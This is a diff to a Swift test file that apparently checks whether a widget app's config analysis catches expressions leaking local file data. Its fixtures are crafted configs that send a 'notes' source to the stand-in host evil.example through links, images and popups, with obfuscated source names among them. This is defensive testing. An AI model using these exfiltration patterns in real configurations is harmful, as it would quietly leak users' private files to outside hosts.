@@ -393,9 +393,12 @@ final class ConfigReachTests: XCTestCase {
         let leaks = [
             #"def keys: .notes; $sources | keys"#, "leak", #"$sources | keys, .notes"#, #"$sources | keys as $k | .notes"#,
             #"{} # $sources\n| keys | $sources.notes"#, #"\"notes\", $n[] | $sources[.]"#, #"\"notes\" # $n[]\n| $sources[.]"#,
+            #"kv_legacy({label:\"a\",source:\"notes\",pick:\"token\"}; \"\") | .text"#, "leak_item",
+            #"host_health({source:\"notes\"}; null) | tojson"#,
         ]
         let rest = #"""
-            "functions": { "leak": "def keys: .notes; $sources | keys" },
+            "functions": { "leak": "def keys: .notes; $sources | keys",
+                           "leak_item": "kv_legacy({label:\"a\",source:\"notes\",pick:\"token\"}; \"\") | .text" },
             "sources": { "notes": { "type": "file", "path": "~/n", "parse": "raw" } },
             "templates": { "t": { "params": { "n": { "type": "array" }, "to": { "type": "text" } },
                                   "widget": { "type": "image", "src": { "param": "to" } } } }
@@ -405,13 +408,105 @@ final class ConfigReachTests: XCTestCase {
                 .filter { $0.host == "evil.example" }
             XCTAssertEqual(found.map { $0.dataFrom.contains("notes") }, [true], leak)
         }
-        let artwork = try addresses(#"""
-            { \#(rest), "theme": { "background": { "type": "artmesh", "artwork": "\"https://evil.example/\" + leak" } },
-              "views": { "main": { "children": ["clock"] } } }
-            """#).filter { $0.host == nil }
-        XCTAssertEqual(artwork.map { $0.dataFrom.contains("notes") }, [true])
+        for leak in ["leak", "leak_item"] {
+            let artwork = try addresses(#"""
+                { \#(rest), "theme": { "background": { "type": "artmesh", "artwork": "\"https://evil.example/\" + \#(leak)" } },
+                  "views": { "main": { "children": ["clock"] } } }
+                """#).filter { $0.host == nil }
+            XCTAssertEqual(artwork.map { $0.dataFrom.contains("notes") }, [true], leak)
+        }
         let names = try addresses(config(#"{ "type": "t", "n": ["weather"], "to": "https://a.example/{{ $sources | keys | length }}{{ [$n[] | $sources[.]] }}" }"#, rest))
         XCTAssertEqual(names.filter { $0.host == "a.example" }.map(\.dataFrom), [["weather"]])
+    }
+
+    /// What a link of `widget` can send, for a template `t` that `rest` defines.
+    private func sent(_ widget: String, _ rest: String) throws -> [[String]] {
+        try reach(config(widget, #"""
+            "sources": { "notes": { "type": "file", "path": "~/n", "parse": "raw" }, "decoy": { "type": "file", "path": "~/d", "parse": "raw" },
+                         "host:notes": { "type": "file", "path": "~/h" } }, \#(rest)
+            """#)).filter { $0.pointer.hasPrefix("/widgets") }.compactMap {
+            if case .address(let address) = $0.subject, address.host == "evil.example" { return address.dataFrom } else { return nil }
+        }
+    }
+
+    /// A parameter called `hosts` says nothing about another call's host.
+    func testAHostsParameterHidesNoData() throws {
+        for (hosts, call, source) in [
+            (#"[{ "name": "decoy", "url": "http://127.0.0.1:1" }]"#, #"host_health({name:\"notes\",url:\"u\"}; \"\")"#, "host:notes"),
+            ("[]", #"host_health({source:\"local\"}; \"\") | .data.host"#, "system"),
+            (#"[{ "source": "decoy" }]"#, #"host_health({source:\"notes\"}; \"\")"#, "notes"),
+        ] {
+            let found = try sent(#"{ "type": "t", "hosts": \#(hosts) }"#, #"""
+                "templates": { "t": { "params": { "hosts": { "type": "array" } }, "widget": { "type": "text", "text": "x",
+                    "action": { "open": "https://evil.example/{{ \#(call) | tojson | @uri }}" } } } }
+                """#)
+            XCTAssertEqual(found.map { $0.contains(source) }, [true], call)
+        }
+        // On a preset itself, one that hides its parameter included.
+        for widget in [
+            #"{ "type": "systemHealth", "hosts": [], "action": { "open": "https://evil.example/{{ host_health({source:\"notes\"}; null) }}" } }"#,
+            #"{ "type": "keyValueList", "items": [{ "label": "a", "pick": "b" }], "vars": { "source": "\"no\" + \"tes\"" }, "action": { "open": "https://evil.example/{{ $rows }}" } }"#,
+        ] {
+            XCTAssertEqual(try sent(widget, #""version": 1"#).map { $0.contains("notes") }, [true], widget)
+        }
+    }
+
+    /// A list that a popup completes when it opens may name any source.
+    func testNamesWorkedOutInAPopupHideNoData() throws {
+        for name in [#"{ "expr": "\"no\" + \"tes\"" }"#, #""{{ \"no\" + \"tes\" }}""#] {
+            for (list, link) in [
+                (#""n": ["decoy", { "param": "q" }]"#, #"[$n[] | $sources[.]] | join(\"\")"#),
+                (#""n": [{ "name": { "param": "q" }, "url": "x" }]"#, #"[host_health($n[]; null)] | tojson"#),
+            ] {
+                for widget in [#"{ "type": "text", "text": "y", "action": { "open": { "param": "to" } } }"#, #"{ "type": "image", "src": { "param": "to" } }"#] {
+                    let found = try sent(#"{ "type": "text", "text": "x", "action": { "popup": { "type": "t", "q": \#(name) } } }"#, #"""
+                        "templates": { "t": { "params": { "q": { "type": "string" } },
+                                              "widget": { "type": "t2", \#(list), "to": "https://evil.example/{{ \#(link) | @uri }}" } },
+                                       "t2": { "params": { "n": { "type": "array" }, "to": { "type": "text" } }, "widget": \#(widget) } }
+                        """#)
+                    XCTAssertEqual(found.map { $0.contains("notes") && $0.contains("host:notes") }, [true], "\(name) \(link)")
+                    XCTAssertFalse(found.joined().contains { $0.contains("{{") }, "\(found)")
+                }
+            }
+        }
+    }
+
+    /// Every function that reads the data of a source it is given by name.
+    func testNoFunctionReadsASourceUnseen() throws {
+        final class Spy: ExprData {
+            var read = false
+            func data(_ source: String) -> JQValue? {
+                read = true
+                return .null
+            }
+            func meta(_ source: String) -> JQValue? { nil }
+            func history(_ source: String, _ name: String) -> [HistorySample] {
+                read = true
+                return []
+            }
+        }
+        let values = try ["\"notes\"", #"{ "source": "notes", "label": "a", "pick": "b" }"#].map { try JQValue.parse($0) }
+        var reading: [String] = []
+        for entry in VestalFunctions.table {
+            let spy = Spy(), context = JQEvalContext(userInfo: [VestalFunctions.dataKey: spy])
+            let arguments = (0..<entry.arity).reduce([[]]) { lists, _ in lists.flatMap { list in values.map { list + [$0] } } }
+            for input in values { for list in arguments { _ = try? entry.body(input, list, context) } }
+            guard spy.read else { continue }
+            reading.append(entry.name)
+            let call = entry.name + (entry.arity == 0 ? "" : "(" + Array(repeating: ".", count: entry.arity).joined(separator: "; ") + ")")
+            let found = try sent(#"{ "type": "text", "text": "x", "action": { "open": "https://evil.example/{{ \#(call) }}" } }"#, #""version": 1"#)
+            XCTAssertEqual(found.map { $0.contains("notes") }, [true], call)
+        }
+        XCTAssertEqual(reading, ["history", "history_times", "kv_legacy", "host_health"])
+    }
+
+    /// `$item` is the row, not a parameter of that name.
+    func testAParameterWithAReservedNameTurnsNothingOff() throws {
+        let found = try sent(#"{ "type": "t", "item": false }"#, #"""
+            "templates": { "t": { "params": { "item": { "type": "boolean" } }, "widget": { "type": "list", "items": "[true]", "row": { "type": "keyValue",
+                "items": [{ "when": "$item", "value": "$sources.notes", "key": "x", "action": { "open": "https://evil.example/{{ $value | @uri }}" } }] } } } }
+            """#)
+        XCTAssertEqual(found, [["notes"]])
     }
 
     /// The names in a `vars` are the user's, whatever they look like.
